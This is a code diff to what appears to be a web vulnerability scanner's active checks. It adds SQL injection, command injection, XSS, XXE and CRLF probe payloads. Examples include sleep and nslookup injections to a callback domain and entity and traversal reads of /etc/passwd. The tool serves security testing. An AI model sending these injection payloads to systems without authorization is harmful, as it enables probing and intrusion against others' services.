@@ -59,6 +59,7 @@ from __future__ import annotations
 import asyncio
 import base64
 import binascii
+import hashlib
 import json
 import statistics
 import random
@@ -255,6 +256,11 @@ def _b64_decode(v: str) -> Optional[tuple[str, bool, bool]]:
     return text, urlsafe, v.endswith("=")
 
 
+def _json_text(v: Any) -> str:
+    """A JSON scalar as the text of an insertion point."""
+    return json.dumps(v) if v is None or isinstance(v, bool) else str(v)
+
+
 def _nested(value: str, layers: tuple, depth: int, out: list[tuple[tuple, str]]) -> None:
     """Collect (layers, piece) for every piece of nested data inside ``value``."""
     if depth >= NESTED_MAX_DEPTH or len(value) > 4000 or len(out) >= NESTED_MAX_POINTS:
@@ -272,8 +278,8 @@ def _nested(value: str, layers: tuple, depth: int, out: list[tuple[tuple, str]])
             obj = None
         if isinstance(obj, dict):
             for k, v in obj.items():
-                if isinstance(v, (str, int, float)) and not isinstance(v, bool):
-                    out.append((layers + (("json", k),), str(v)))
+                if not isinstance(v, (dict, list)):
+                    out.append((layers + (("json", k),), _json_text(v)))
                     if isinstance(v, str):
                         _nested(v, layers + (("json", k),), depth + 1, out)
             return
@@ -456,8 +462,8 @@ def insertion_points(base: Base, kinds: tuple[str, ...] = IP_KINDS,
                 obj = json.loads(base.body)
                 if isinstance(obj, dict):
                     for k, v in obj.items():
-                        if isinstance(v, (str, int, float)) and not isinstance(v, bool):
-                            out.append(InsertionPoint("json", k, str(v)))
+                        if not isinstance(v, (dict, list)):
+                            out.append(InsertionPoint("json", k, _json_text(v)))
                 leaves: list[tuple[tuple, Any]] = []
                 if isinstance(obj, list):
                     _json_leaves({0: obj}, (), 0, leaves)        # root array: paths start at [i]
@@ -567,6 +573,9 @@ def build(base: Base, ip: InsertionPoint, value: str, raw: bool = False) -> tupl
 
 # -- responses ---------------------------------------------------------------------------
 CANCELLED = "cancelled"            # Resp.error of a request that was not sent: the scan was cancelled
+
+
+MAX_TEXT = 400_000        # characters of an answer the checks look at
 
 
 @dataclass
@@ -969,12 +978,21 @@ async def check_sqli(c: Ctx, ip: InsertionPoint) -> None:
         same = await _bool_same(c)
         pairs_str = [("' AND '1'='1", "' AND '1'='2"), ("' AND 'bw'='bw", "' AND 'bw'='wb")]
         pairs_num = [(" AND 1=1", " AND 1=2"), (" AND 7>3", " AND 7<3")]
-        for pairs in ([pairs_str, pairs_num] if ip.value.lstrip("-").isdigit() else [pairs_str]):
+        # LIKE '%value%': the literal goes on with %, which only LIKE takes for "anything"
+        pairs_like = [("%' AND '1' LIKE '1", "%' AND '1' LIKE '2"), ("%' AND 'bw' LIKE 'bw", "%' AND 'bw' LIKE 'wb")]
+        in_like = False               # inside LIKE '%value%' both sides of pairs_str are false: one page, not the baseline
+        for pairs in ([pairs_str, pairs_num] if ip.value.lstrip("-").isdigit() else [pairs_str]) + [pairs_like]:
+            if pairs is pairs_like and not in_like:
+                break
             confirmed, last = 0, None
             pl = [x for pair in pairs for x in pair]
             for t, f in pairs:
                 rt = await c.attack(ip, ip.value + t)
+                if pairs is pairs_like and not same(rt, c.baseline, [t, f]):
+                    break                           # the false side cannot make it a hit
                 rf = await c.attack(ip, ip.value + f)
+                if pairs is pairs_str:
+                    in_like = not same(rt, c.baseline, [t, f]) and same(rf, rt, [t, f])
                 # every false answer alike: a one-off change of the page is not a false condition
                 if (same(rt, c.baseline, [t, f]) and not same(rf, c.baseline, [t, f])
                         and not same(rf, rt, [t, f]) and (last is None or same(rf, last[3], pl))):
@@ -985,7 +1003,8 @@ async def check_sqli(c: Ctx, ip: InsertionPoint) -> None:
             sure = None
             if confirmed == len(pairs):
                 t, f, rt, rf = last
-                form = "' AND '{a}'='{b}" if pairs is pairs_str else " AND {a}={b}"
+                form = ("' AND '{a}'='{b}" if pairs is pairs_str else "%' AND '{a}' LIKE '{b}" if pairs is pairs_like
+                        else " AND {a}={b}")
                 sure = await _bool_repeats(c, ip, form, True, same, (f, rf))
             if sure:
                 c.report("sqli", ip, ip.value + t,
@@ -1012,7 +1031,7 @@ SQLI_TIME_FORMS = ("'||pg_sleep({N})--", "' AND SLEEP({N})-- -", "'; WAITFOR DEL
                    "'||dbms_pipe.receive_message(('a'),{N})--", "' AND (SELECT {N} FROM (SELECT SLEEP({N}))x)-- -")
 SQLI_TIME_FORMS_NUM = (" AND SLEEP({N})", ";SELECT pg_sleep({N})--")
 CMDI_TIME_FORMS = ("||ping -c {N1} 127.0.0.1||", ";sleep {N};", "|sleep {N}", "$(sleep {N})", "`sleep {N}`",
-                   "&& sleep {N} &&", "& ping -n {N1} 127.0.0.1 &")
+                   "&& sleep {N} &&", "& ping -n {N1} 127.0.0.1 &", "'|sleep {N}|echo '")
 NOSQLI_TIME_FORMS = ("';sleep({MS});'", "'||sleep({MS})||'", "' && sleep({MS}) && '1'=='1")
 TIMING_SAMPLES = 5            # baseline requests that measure the target's own jitter
 TIMING_NOISE_RATIO = 0.25     # skip timing when the jitter exceeds this share of the short delay
@@ -1225,6 +1244,8 @@ def _xss_probes(c: XssCtx, mark: str) -> list[tuple[str, str, bool]]:
         if c.quote == "`":
             probes.insert(0, (f"${{{mark}}}", f"${{{mark}}}", True))
         probes.insert(0, (f"{c.quote}-{mark}-{c.quote}", f"{c.quote}-{mark}", True))
+        # a page that puts a backslash before a quote but not before a backslash: it escapes ours, and the quote closes
+        probes.append((f"\\{c.quote}-{mark}//", f"\\\\{c.quote}-{mark}", True))
     else:
         probes.insert(0, (f";{mark}(1);", f";{mark}(1);", True))
     return probes
@@ -1280,6 +1301,9 @@ def _runs_as_url(text: str, url: str, attr: str) -> bool:
 async def check_xss(c: Ctx, ip: InsertionPoint) -> None:
     canary = "bw" + _rand(8)
     r = await c.attack(ip, ip.value + canary)
+    # a page that prints the value in capitals: tags, attributes and handlers work in capitals too
+    case = str.upper if canary not in r.text and canary.upper() in r.text else str
+    canary = case(canary)
     if canary not in r.text or _not_markup(r):
         return
     if r.text.count(canary) > _MAX_ECHOES:
@@ -1292,6 +1316,7 @@ async def check_xss(c: Ctx, ip: InsertionPoint) -> None:
         probes = [] if place in probed else _xss_probes(ctx, "bwx" + _rand(5))
         probed.add(place)
         for suffix, literal, same_quote in probes:
+            suffix, literal = case(suffix), case(literal)
             payload = ip.value + canary + suffix
             rr = await c.attack(ip, payload)
             # canary + literal contiguous: an escape inserted between them (\' in a JS
@@ -1307,7 +1332,7 @@ async def check_xss(c: Ctx, ip: InsertionPoint) -> None:
                 return
         if ctx.kind == "attr" and ctx.attr in _URL_ATTRS - {"srcdoc"}:
             # The value may *be* the URL: try a javascript: URL as the whole value.
-            js = f"javascript:bwx{_rand(5)}(1)"
+            js = case(f"javascript:bwx{_rand(5)}(1)")
             rr = await c.attack(ip, js)
             if _runs_as_url(rr.text, js, ctx.attr):
                 c.report("xss", ip, js, f"context: {ctx.attr} attribute value is the injected javascript: URL: "
@@ -1886,6 +1911,8 @@ def render_text(url: str, proxy: str, timeout: float = 15.0) -> str:
     from blackwall import cdp
     with cdp.Browser(proxy, timeout=timeout + 10, dismiss_dialogs=True) as b:
         s = b.new_page()
+        # tool traffic, like the scan's own requests: a payload address must not become the base of the next scan
+        b.call("Network.setExtraHTTPHeaders", {"headers": {"X-Blackwall-Source": "scanner"}}, s)
         mark = b.mark()
         b.call("Page.navigate", {"url": url}, s)
         b.wait_event("Page.loadEventFired", s, mark, timeout)
@@ -1975,7 +2002,8 @@ async def check_cmdi(c: Ctx, ip: InsertionPoint) -> None:
             if prod in r.text:
                 c.report("cmdi", ip, ip.value + p, f"shell arithmetic {a}*{b} = {prod} returned: {_snippet(r.text, prod, 60)}", r, "firm")
                 return
-        for p in (f"$(echo $(({a}*{b})))", f"`echo $(({a}*{b}))`", f"&set /a {a}*{b}&"):
+        # the last one: a value inside single quotes, where the shell reads nothing until they are closed
+        for p in (f"$(echo $(({a}*{b})))", f"`echo $(({a}*{b}))`", f"&set /a {a}*{b}&", f"'&echo $(({a}*{b}))&echo '"):
             r = await c.attack(ip, ip.value + p)
             if prod in r.text:
                 c.report("cmdi", ip, ip.value + p, f"{a}*{b} = {prod} returned", r, "firm")
@@ -1990,7 +2018,8 @@ async def check_cmdi(c: Ctx, ip: InsertionPoint) -> None:
     # (time-based: check_cmdi_time, run later on its own)
     dom = c.oast_new(f"cmdi {ip.label}")
     if dom:
-        for p in (f"||nslookup {dom}||", f";nslookup {dom};", f"$(nslookup {dom})", f"`nslookup {dom}`", f"&nslookup {dom}&"):
+        for p in (f"||nslookup {dom}||", f";nslookup {dom};", f"$(nslookup {dom})", f"`nslookup {dom}`", f"&nslookup {dom}&",
+                  f"'&nslookup {dom}&echo '"):
             await c.attack(ip, ip.value + p)
 
 
@@ -2007,6 +2036,8 @@ async def check_traversal(c: Ctx, ip: InsertionPoint) -> None:
     if "/" in ip.value:   # prefix-preserving: /var/www/images/../../../etc/passwd
         payloads.append((ip.value.rsplit("/", 1)[0] + "/" + d + "etc/passwd", False))
     for p, raw in payloads:
+        if "\x00" in p and any("\x00" in v for _k, v in build(c.base, ip, p)[1]):
+            continue                  # no header can carry a NUL (a cookie): nothing would be sent
         r = await c.attack(ip, p, raw=raw)
         hit = _file_hit(r.text, PASSWD, WININI)
         if hit:
@@ -2038,21 +2069,31 @@ def _doctype(xml: str) -> tuple[int, bool, int]:
     return 0, False, 0
 
 
+# The text of an element, or a whole CDATA section (one that is never closed takes the rest of the body: linear)
+_XML_TEXT = re.compile(r">(\s*[^<>\s][^<>]*)(?=<)|(<!\[CDATA\[(?:.*?\]\]>|.*\Z))", re.S)
+XML_MAX_NODES = 6             # elements of one XML body tried for XXE (two requests each)
+
+
 async def check_xml(c: Ctx, ip: InsertionPoint) -> None:
     """XXE on XML bodies (ip.kind == 'xml')."""
     body = c.base.body.decode("utf-8", "replace")
     decl = re.match(r"\ufeff?\s*(?:<\?xml[^>]*\?>)?", body)       # a byte order mark stays in front of everything
     prolog, rest = body[:decl.end()], body[decl.end():]
     at, subset, end = _doctype(rest)
-    nodes = list(re.compile(r">([^<>\s][^<>]*)<").finditer(rest, end))[:6]
+    nodes = [m.span(m.lastindex) for m in _XML_TEXT.finditer(rest, end)
+             if m[1] or m[2].endswith("]]>") and m[2][9:-3].strip()]
     if not nodes:
         c.log(f"no element with text in the XML body, it is not tested for XXE: {c.base.url}")
+    if len(nodes) > XML_MAX_NODES:
+        c.log(f"only {XML_MAX_NODES} of {len(nodes)} XML elements with text are tested for XXE (at most {XML_MAX_NODES} per "
+              f"request): {c.base.url}")
+        nodes = nodes[:XML_MAX_NODES]
     dom = c.oast_new("xxe (body)")
-    for m in nodes:
+    for start, stop in nodes:
         for system, kind in (("file:///etc/passwd", "file"),) + (((f"http://{dom}/", "oast"),) if dom else ()):
             entity = f'<!ENTITY bwx SYSTEM "{system}">'
             entity = entity if subset else f" [{entity}]" if end else f"<!DOCTYPE bw [{entity}]>"
-            doc = prolog + rest[:at] + entity + rest[at:m.start(1)] + "&bwx;" + rest[m.end(1):]
+            doc = prolog + rest[:at] + entity + rest[at:start] + "&bwx;" + rest[stop:]
             r = await c.attack(ip, doc, raw=True)
             if kind == "file":
                 hit = _file_hit(r.text, PASSWD)
@@ -2112,12 +2153,17 @@ async def check_redirect(c: Ctx, ip: InsertionPoint) -> None:
 
 
 async def check_crlf(c: Ctx, ip: InsertionPoint) -> None:
-    if ip.kind in ("header", "json", "xml"):
+    if ip.kind in ("header", "xml"):
         return
     name = "X-Bw-" + _rand(5)
-    for p in (f"%0d%0a{name}:%20injected", f"%0a{name}:%20injected", f"%E5%98%8A%E5%98%8D{name}:%20injected"):
-        r = await c.attack(ip, _enc(ip.value) + p, raw=True)
-        if r.header(name) == "injected":
+    # JSON, multipart and nested values are not URL-decoded by the server: real line breaks, encoded as the place needs
+    # (a cookie value that is only split at ":" or "|" has no such encoding: the percent forms, as for a whole cookie)
+    plain = ip.kind in ("json", "multipart") or any(ip.kind != "cookie" or step[0] != "split" for step in ip.layers)
+    for p in ((f"\r\n{name}: injected", f"\n{name}: injected") if plain else
+              (f"%0d%0a{name}:%20injected", f"%0a{name}:%20injected", f"%E5%98%8A%E5%98%8D{name}:%20injected")):
+        r = await c.attack(ip, ip.value + p if plain else _enc(ip.value) + p, raw=not plain)
+        # the name is random, so a header of that name proves the split; after the value comes the rest of the line it was in
+        if r.header(name).startswith("injected"):
             c.report("crlf", ip, ip.value + p, f"response header injected: {name}: injected", r, "firm")
             return
 
@@ -2246,23 +2292,22 @@ async def scan_request(job: dict, base: Base, send, report, oast_new) -> None:
             if job["state"] != "running":
                 return
             job["current"] = f"{base.method} {urlsplit(base.url).path} · {ip.label}"
-            try:
-                if ip.kind == "xml":
-                    if "xxe" in job["checks"]:
-                        await _guarded(job, f"{ip.label} (xxe)", check_xml, ctx, ip)
-                else:
-                    for name in checks:
-                        if job["state"] != "running":
-                            return
-                        if name == "xxe":
-                            if ip.kind not in ("header", "cookie"):
-                                await _guarded(job, f"{ip.label} (xxe)", check_xinclude, ctx, ip)
-                            continue
-                        if name == "sspp" or (name == "traversal" and ip.kind == "header"):
-                            continue
-                        await _guarded(job, f"{ip.label} ({name})", CHECK_FUNCS[name], ctx, ip)
-                await _run_plugins(job, ctx, ip, report_hit)
-            finally:
+            if ip.kind == "xml":
+                if "xxe" in job["checks"]:
+                    await _guarded(job, f"{ip.label} (xxe)", check_xml, ctx, ip)
+            else:
+                for name in checks:
+                    if job["state"] != "running":
+                        return
+                    if name == "xxe":
+                        if ip.kind not in ("header", "cookie"):
+                            await _guarded(job, f"{ip.label} (xxe)", check_xinclude, ctx, ip)
+                        continue
+                    if name == "sspp" or (name == "traversal" and ip.kind == "header"):
+                        continue
+                    await _guarded(job, f"{ip.label} ({name})", CHECK_FUNCS[name], ctx, ip)
+            await _run_plugins(job, ctx, ip, report_hit)
+            if job["state"] == "running":          # a point cut off by a cancel was not tested
                 job["points_done"] += 1
 
     # every point is waited for, so that nothing is still sending when an error ends the scan
@@ -2363,10 +2408,72 @@ def _json_names(node: Any, path: str, depth: int, out: set[str]) -> None:
         _json_names(v, name, depth + 1, out)
 
 
+_GQL_LITERAL = re.compile(r'"(?:\\.|[^"\\])*(?:"|\\?\Z)|(?<![\w$])-?\d[\d.]*', re.S)
+_GQL_DOCUMENT = re.compile(r"\s*(?:(?:query|mutation|subscription|fragment)\b|\{)")
+
+
+def _gql_document(text: Any) -> str:
+    """A digest of a GraphQL document without its literals, comments and spacing; "" for any other text (the words of a
+    search form are often called "query" too)."""
+    if not isinstance(text, str) or "{" not in text:
+        return ""
+    plain = re.sub(r"#[^\n]*", " ", _GQL_LITERAL.sub("0", text))
+    if not _GQL_DOCUMENT.match(plain):
+        return ""
+    return hashlib.sha256(" ".join(re.sub(r"[\s,]+|([{}():])", r" \1 ", plain).split()).encode("utf-8", "replace")).hexdigest()[:16]
+
+
+def _operation(data: Any) -> str:
+    """Which operation a GraphQL or JSON-RPC message asks for ("" for anything else): on one URL, with the same member
+    names, two operations are two endpoints."""
+    if isinstance(data, list):
+        return ",".join(sorted({op for x in data if isinstance(x, dict) and (op := _operation(x))}))
+    if not isinstance(data, dict):
+        return ""
+    ext, params = data.get("extensions"), data.get("params")
+    if isinstance(ext, str):            # in a URL it is JSON text
+        try:
+            ext = json.loads(ext)
+        except (ValueError, RecursionError):
+            ext = None
+    stored = ext.get("persistedQuery") if isinstance(ext, dict) else None
+    ids = [stored.get("sha256Hash") if isinstance(stored, dict) else None,
+           *(data.get(k) for k in ("operationName", "doc_id", "documentId", "queryId"))]
+    # a stored query's hash is sent alone or next to the document: the document is enough then
+    parts = [doc, str(ids[1] or "")] if (doc := _gql_document(data.get("query"))) else \
+        [str(x) for x in ids if isinstance(x, (str, int)) and x] if "variables" in data or ids[0] or ids[1] else []
+    if not parts and isinstance(data.get("method"), str) and ("jsonrpc" in data or "params" in data):
+        parts = [data["method"]]
+        if data["method"] in ("tools/call", "prompts/get") and isinstance(params, dict):      # MCP
+            parts.append(str(params.get("name")))
+    return "/".join(parts)
+
+
+def _request_operation(sp, body: bytes, ctype: str) -> str:
+    """``_operation`` of a request: from its JSON, GraphQL or form body, else from its query string (GraphQL over GET)."""
+    if body and "application/graphql" in ctype and "json" not in ctype:
+        return _gql_document(body.decode("utf-8", "replace"))
+    try:
+        if body and _json_body(ctype, body):
+            data = json.loads(body)
+        elif body and "multipart/form-data" in ctype:      # GraphQL file upload
+            data = json.loads(next((body[a:b] for n, _f, a, b in _multipart_parts(body) if n == "operations"), b"0"))
+        elif body and "x-www-form-urlencoded" in ctype:
+            data = dict(parse_qsl(body.decode("utf-8", "replace")))
+        else:
+            data = None
+        op = _operation(data)
+    except (ValueError, RecursionError):
+        op = ""
+    return op or _operation(dict(parse_qsl(sp.query)))
+
+
 def request_key(method: str, url: str, body: bytes, ctype: str) -> str:
-    """Same endpoint (scheme, host, port, path) + same parameter names = same scan target."""
+    """Same endpoint (scheme, host, port, path) + same parameter names + same GraphQL / JSON-RPC operation = same scan
+    target."""
     sp = urlsplit(url)
     names = sorted(k for k, _ in parse_qsl(sp.query, keep_blank_values=True))
+    op = _request_operation(sp, body, ctype)
     fields: list[str] = []
     if body and _json_body(ctype, body):
         found: set[str] = set()
@@ -2380,4 +2487,4 @@ def request_key(method: str, url: str, body: bytes, ctype: str) -> str:
     elif body and "x-www-form-urlencoded" in ctype:
         fields = sorted(k for k, _ in parse_qsl(body.decode("utf-8", "replace"), keep_blank_values=True))
     host = sp.netloc.rpartition("@")[2].lower().removesuffix({"http": ":80", "https": ":443"}.get(sp.scheme, "\0"))
-    return f"{method.upper()} {sp.scheme}://{host}{sp.path}?{'&'.join(names)} {'&'.join(fields)}"
+    return f"{method.upper()} {sp.scheme}://{host}{sp.path}?{'&'.join(names)} {'&'.join(fields)}" + (f" {op}" if op else "")
